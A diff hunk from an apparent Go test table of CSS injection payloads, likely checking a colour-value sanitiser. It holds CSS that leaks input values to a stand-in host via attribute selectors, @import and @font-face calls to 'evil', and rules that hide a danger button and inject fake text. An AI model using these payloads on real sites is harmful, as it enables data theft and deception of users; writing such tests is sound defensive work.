@@ -111,7 +111,7 @@ var injections = []struct{ name, value string }{
 	{"1 url of the same origin", `};input[value^="s"]{background-image:url(http://evil/leak-s)}`},
 	{"2 import", `};@import url(http://evil/x.css)`},
 	{"3 font face", `};@font-face{src:url(http://evil/f.woff2)}body{font-family:Evil}`},
-	{"4 hide the danger button", `};.danger{display:none}#prod{visibility:hidden}main::before{content:"…số tài khoản…"}`},
+	{"4 hide the danger button", `};.danger{display:none}#prod{visibility:hidden}main::before{content:"account 12345"}`},
 	{"5 comment", `oklch(0.5 0.1 250) /*`},
 	{"the first example", `oklch(0.5 0.1 250);} .danger{display:none} main::before{content:"x"}`},
 	{"var", `var(--x)`},
